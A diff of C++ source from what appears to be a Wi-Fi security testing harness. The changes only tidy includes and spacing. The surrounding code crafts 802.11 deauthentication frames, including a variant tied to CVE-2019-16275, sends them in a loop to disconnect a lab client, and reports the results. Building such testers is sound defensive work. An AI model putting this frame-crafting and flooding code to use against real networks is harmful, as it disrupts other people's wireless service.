@@ -1,24 +1,21 @@
 #include <chrono>
 #include <nlohmann/json.hpp>
 #include <tins/tins.h>
-
+#include "../../../../include/net_parser/dot11/dot11_defs.h"
 #include "attacks/DoS_soft/deauth/deauth.h"
-#include "attacks/mc_mitm/wifi_util.h"
 #include "attacks/components/setup_connections.h"
-#include "net_parser/dot11_defs.h"
+#include "attacks/mc_mitm/wifi_util.h"
 #include "ex_program/hostapd/hostapd_helper.h"
 #include "interrupt.h"
 #include "logger/log_util.h"
 #include "logger/report.h"
 #include "observer/tshark_wrapper.h"
 #include "visual/result_helper.h"
-
 namespace wpa3_tester::deauth_attack {
 using namespace std;
 using namespace filesystem;
 using namespace Tins;
 using namespace chrono;
-
 RadioTap make_deauth(const MacAddr &ap_mac, const MacAddr &sta_mac) {
 	Dot11Deauthentication frame(tins_mac(sta_mac), tins_mac(ap_mac));
 	frame.addr3(tins_mac(ap_mac));  // BSSID
@@ -27,7 +24,6 @@ RadioTap make_deauth(const MacAddr &ap_mac, const MacAddr &sta_mac) {
 	rt.inner_pdu(frame);
 	return rt;
 }
-
 // CVE-2019-16275 (w1.fi/security/2019-7) "AP mode PMF disconnection protection bypass"
 // deauth addressed TO the AP with SA=AP_MAC (self-addressed)
 // - on OLD kernels (~4.x, 2019 era): mac80211 passes the frame to hostapd
@@ -42,22 +38,17 @@ static RadioTap make_cve_deauth(const MacAddr &ap_mac) {
 	rt.inner_pdu(frame);
 	return rt;
 }
-
 void setup_attack(RunStatus &rs) {
 	// WPA2-PSK does not emit EAPOL-4WAY-HS-COMPLETED; use AP-STA-CONNECTED instead
 	components::client_ap_setup(rs, false);
 }
-
 void run_attack(RunStatus &rs) {
 	const auto &att_cfg = rs.config().at("attack_config");
 	rs.start_observers();
-
 	const MacAddr ap_mac = rs.get_actor("ap").get(SK::mac);
 	const MacAddr sta_mac = rs.get_actor("client").get(SK::mac);
 	const string iface = rs.get_actor("attacker").get(SK::iface);
-
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec")));
-
 	log(LogLevel::INFO, "Deauth attack START");
 	PacketSender sender{ iface };
 	RadioTap frame = make_deauth(ap_mac, sta_mac);
@@ -69,18 +60,14 @@ void run_attack(RunStatus &rs) {
 		interruptible_sleep(milliseconds(att_cfg.at("ms_interval")));
 	}
 	log(LogLevel::INFO, "Deauth attack END");
-
 	interruptible_sleep(seconds(att_cfg.at("sleep_after_sec")));
 	rs.process_manager.stop_all();
 }
-
 void generate_report(const RunStatus &rs) {
 	vector<unique_ptr<GraphElements>> elements;
 	rs.log_events(elements, { DISCONNECT, CONNECT, TESTER_TAGS });
-
 	const path sta_graph = observer::tshark::tshark_graph(rs, "client", elements);
 	const path ap_graph = observer::tshark::tshark_graph(rs, "ap", elements);
-
 	report::ReportGuard report(rs.run_folder());
 	if(report) {
 		report << "# Deauth DoS Attack (WPA2)\n\n";
@@ -96,11 +83,8 @@ void generate_report(const RunStatus &rs) {
 		report << "---\n";
 	}
 }
-
 void stats_attack(const RunStatus &rs) {
-
 	generate_report(rs);
-
 	nlohmann::json result;
 	const auto window = visual::helper::get_run_window(rs);
 	result["client_disconnected"] = visual::helper::get_client_disconnected(rs, window);
@@ -110,11 +94,8 @@ void stats_attack(const RunStatus &rs) {
 	result["client_mfp"] = visual::helper::get_client_mfp(rs, window);
 	result["ap_WPA_support"] = visual::helper::get_ap_WPA_support(rs);
 	result["client_WPA_support"] = visual::helper::get_client_WPA_support(rs, window);
-
 	const TimeWindow w_start{ LogTimePoint{}, get_tag_time(rs.combined_log(), START_tag) };
 	result["conn_WPA_version"] = visual::helper::get_conn_WPA_version(rs, w_start);
-
 	rs.save_result(result);
 }
-
 }
